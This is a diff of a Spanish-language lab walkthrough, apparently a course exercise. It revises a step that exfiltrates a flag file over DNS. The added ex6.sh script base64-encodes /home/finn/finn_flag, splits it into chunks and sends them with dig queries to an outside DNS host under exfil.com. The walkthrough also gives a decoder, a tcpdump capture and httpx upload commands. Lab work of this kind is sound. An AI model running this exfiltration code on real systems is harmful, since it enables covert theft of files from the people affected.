@@ -277,117 +277,84 @@ echo
 
 ## 6. Chop Chop (igual, con más datos por query)
 
-📍 **Terminal única — crear `ex.sh`**. El primer intento con nombres de variable largos y
-manejo de `sys.argv` dio `400 Script too large` (el daemon de la VM tiene un límite de tamaño) —
-esta versión es la misma lógica pero compacta, con IP/path hardcodeados (para la prueba local se
-genera una variante con `sed`, más abajo):
+La VM no tiene un server DNS real respondiendo: el kernel de Kali devuelve ICMP "puerto
+inalcanzable" al toque (nada escucha en el 53), así que cada `dig` falla rápido — no hace falta
+paralelizar, un `for` secuencial con `+time=1 +retry=0` ya entra sobrado en el límite de 5s. Si el
+flag es muy grande igual, el script manda solo la mitad de los chunks por ejecución (se sube dos
+veces, una por mitad) para no acercarse al límite.
+
+📍 **Terminal única — crear `ex6.sh`** (la mitad que manda se define con `MITAD`, lo cambiamos
+con `sed` antes de subir cada vez):
 
 ```bash
-cat > ex.sh << 'EOF'
-#!/usr/bin/env python3
-import base64,subprocess,time
-F="/home/finn/finn_flag"
-S="10.168.192.2"
-e=base64.urlsafe_b64encode(open(F,"rb").read()).decode().rstrip("=")
-c=[e[i:i+220] for i in range(0,len(e),220)]
-t=len(c)
-for i,x in enumerate(c,1):
-    s=f"{i:06d}-{t:06d}"
-    l=[x[j:j+55] for j in range(0,len(x),55)]
-    q=".".join([s]+l+["exfil.test"])+"."
-    subprocess.Popen(["dig",f"@{S}",q,"A","+time=1","+tries=1","+notcp","+noedns","+nosearch"],stdout=subprocess.DEVNULL,stderr=subprocess.DEVNULL)
-time.sleep(2)
+cat > ex6.sh << 'EOF'
+#!/usr/bin/python3
+import base64, subprocess, time
+
+time.sleep(0.1)
+
+with open('/home/finn/finn_flag', 'rb') as f:
+    data = base64.b64encode(f.read()).decode().replace('+', '-').replace('/', '_').replace('=', '')
+
+chunk_size = 50
+chunks = [data[i:i+chunk_size] for i in range(0, len(data), chunk_size)]
+mid = (len(chunks) + 1) // 2
+MITAD = 1  # 1 = primera mitad, 2 = segunda mitad
+
+sel = list(enumerate(chunks, start=1))[:mid] if MITAD == 1 else list(enumerate(chunks, start=1))[mid:]
+
+for i, chunk in sel:
+    domain = f"{i}.{chunk}.exfil.com"
+    subprocess.run(['dig', '+time=1', '+retry=0', '+short', domain, '@10.168.192.2'], capture_output=True)
 EOF
-chmod +x ex.sh
+chmod +x ex6.sh
 ```
 
-📍 **Terminal única — crear el decodificador** (lo vamos a usar tanto en la prueba local como en
-la real):
+📍 **Terminal única — crear el decodificador**:
 
 ```bash
-cat > /tmp/g2_chop_decode.py << 'EOF'
-import sys
-import base64
+cat > /tmp/decode.py << 'EOF'
+import re, base64
 
-qnames_file = sys.argv[1] if len(sys.argv) > 1 else "/tmp/qnames_test.txt"
-zone = sys.argv[2] if len(sys.argv) > 2 else "exfil.test"
-zone_labels = [x.lower() for x in zone.split(".")]
+with open('/tmp/dns_capture.txt') as f:
+    content = f.read()
 
-parts = {}
-expected = None
+matches = re.findall(r'A\? (\d+)\.([A-Za-z0-9_-]+)\.exfil\.com', content)
 
-with open(qnames_file) as f:
-    for line in f:
-        labels = line.strip().rstrip(".").split(".")
-        if len(labels) < len(zone_labels) + 2:
-            continue
-        if [x.lower() for x in labels[-len(zone_labels):]] != zone_labels:
-            continue
-        try:
-            seq, total = map(int, labels[0].split("-"))
-        except ValueError:
-            continue
-        expected = total
-        parts[seq] = "".join(labels[1:-len(zone_labels)])
+seen = {}
+for idx, chunk in matches:
+    seen[int(idx)] = chunk
 
-if expected is None:
-    raise SystemExit("No se encontraron consultas validas en " + qnames_file)
-
-missing = set(range(1, expected + 1)) - set(parts)
-if missing:
-    raise SystemExit(f"Faltan fragmentos: {sorted(missing)}")
-
-encoded = "".join(parts[i] for i in range(1, expected + 1))
-encoded += "=" * (-len(encoded) % 4)
-print(base64.urlsafe_b64decode(encoded).decode(errors="replace"))
+chunks = [seen[i] for i in sorted(seen.keys())]
+data = ''.join(chunks).replace('-', '+').replace('_', '/')
+pad = (4 - len(data) % 4) % 4
+print(base64.b64decode(data + '=' * pad).decode())
 EOF
 ```
 
-Si falta `tshark`: `sudo apt install -y tshark`.
-
-📍 **Terminal 1 — prueba local**:
+📍 **Terminal 1 — escuchar** (dejarlo corriendo todo el proceso, local y real):
 
 ```bash
-python3 -c "open('/tmp/test_flag','wb').write(b'TEST-' + b'A'*700)"
-sudo rm -f /tmp/chop_test.pcap
-sudo tcpdump -ni lo -s0 -w /tmp/chop_test.pcap 'udp dst port 53'
+sudo tcpdump -i eth1 -A udp port 53 2>/dev/null | tee /tmp/dns_capture.txt
 ```
 
-📍 **Terminal 2 — prueba local**:
+📍 **Terminal 2 — subir y ejecutar, las dos mitades**. `ex6.sh` ya tiene `MITAD = 1` por default:
 
 ```bash
-sed -e 's#/home/finn/finn_flag#/tmp/test_flag#' -e 's/10\.168\.192\.2/127.0.0.1/' ex.sh > ex_local_test.py
-chmod +x ex_local_test.py
-./ex_local_test.py
+httpx -m POST -d user 'finn' -d script "$(base64 -w0 ex6.sh)" http://10.168.192.7:80
 ```
 
-Cortá el `tcpdump` de la Terminal 1 (Ctrl+C) y decodificá:
+Esperá a que termine (unos segundos), después la segunda mitad:
 
 ```bash
-sudo tshark -r /tmp/chop_test.pcap -Y 'dns.flags.response == 0' -T fields -e dns.qry.name > /tmp/qnames_test.txt
-python3 /tmp/g2_chop_decode.py /tmp/qnames_test.txt
+sed -i 's/MITAD = 1/MITAD = 2/' ex6.sh
+httpx -m POST -d user 'finn' -d script "$(base64 -w0 ex6.sh)" http://10.168.192.7:80
 ```
 
-Si imprime el texto de prueba completo, pasar al real:
-
-📍 **Terminal 1 — real**:
+📍 **Terminal única — decodificar** (con las dos mitades ya capturadas en `/tmp/dns_capture.txt`):
 
 ```bash
-sudo rm -f /tmp/chop.pcap
-sudo tcpdump -ni eth1 -s0 -w /tmp/chop.pcap 'udp dst port 53 and dst host 10.168.192.2'
-```
-
-📍 **Terminal 2 — real**:
-
-```bash
-httpx -m POST -d user 'finn' -d script "$(base64 -w0 ex.sh)" http://10.168.192.7:80
-```
-
-Cortá el `tcpdump` de la Terminal 1 (Ctrl+C) y decodificá:
-
-```bash
-sudo tshark -r /tmp/chop.pcap -Y 'dns.flags.response == 0' -T fields -e dns.qry.name > /tmp/qnames.txt
-python3 /tmp/g2_chop_decode.py /tmp/qnames.txt
+python3 /tmp/decode.py
 ```
 
 > **Pregunta de la consigna — nombre de la técnica y prevención**: esto es **exfiltración de datos
